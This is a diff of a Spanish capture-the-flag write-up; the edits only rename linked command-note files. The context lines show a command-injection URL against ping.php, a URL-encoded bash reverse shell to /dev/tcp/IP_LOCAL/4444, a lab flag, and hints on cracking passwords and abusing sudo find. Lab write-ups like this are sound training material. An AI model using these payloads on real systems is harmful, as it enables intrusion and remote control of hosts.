@@ -92,7 +92,7 @@ Payload equivalente:
 - Indicador de éxito: redirección al panel con cookie `PHPSESSID` nueva (guárdala, la necesitas después).
 - Desde el navegador se puede inspeccionar la petición con las *Dev Tools* (pestaña Red) y repetirla con `curl` usando `-H "Cookie: PHPSESSID=..."`.
 
-> Ver `Comando Rapido/SQLmap.md` (sección *Bypass de login*) y `Comando Rapido/Enumeracion web.md`.
+> Ver `Comando Rapido/SQLmap.md` (sección *Bypass de login*) y `Comando Rapido/Gobuster.md`.
 
 ---
 
@@ -166,7 +166,7 @@ El parámetro `host` se pasa directamente a un comando de shell, así que funcio
 http://IP/admin/sysmaint-checks/ping.php?host=127.0.0.1;id
 ```
 
-Con la inyección confirmada, reverse shell codificada en la URL (usamos [Penelope](https://github.com/brightio/penelope) como handler, ver `Comando Rapido/Penelope — reverse shell.md`):
+Con la inyección confirmada, reverse shell codificada en la URL (usamos [Penelope](https://github.com/brightio/penelope) como handler, ver `Comando Rapido/Penelope.md`):
 
 ```
 http://IP/admin/sysmaint-checks/ping.php?host=127.0.0.1;bash+-c+%22bash+-i+%3E%26+/dev/tcp/IP_LOCAL/4444+0%3E%261%22
@@ -288,4 +288,4 @@ THM{d999a1f6319a9c5b48c067dfab314ba2}
 4. **Las contraseñas de CTF no están en rockyou**: wordlist temática + `hashcat --stdout -r dive.rule` y contra el servicio correcto (SSH, no el login web).
 5. **`sudo -l` siempre** — el `NOPASSWD: /usr/bin/find` de `jford` fue el cierre.
 
-> Comandos relacionados: `Comando Rapido/Enumeracion web.md`, `Comando Rapido/SQLmap.md`, `Comando Rapido/Shells y transferencia.md`, `Comando Rapido/Fuerza bruta y crackeo.md`, `Comando Rapido/Escalada de privilegios Linux.md`, `Comando Rapido/Penelope — reverse shell.md`.
+> Comandos relacionados: `Comando Rapido/Gobuster.md`, `Comando Rapido/SQLmap.md`, `Comando Rapido/Reverse shells.md`, `Comando Rapido/Hashcat.md`, `Comando Rapido/Hydra.md`, `Comando Rapido/Sudo y su.md`, `Comando Rapido/Find.md`, `Comando Rapido/Penelope.md`.
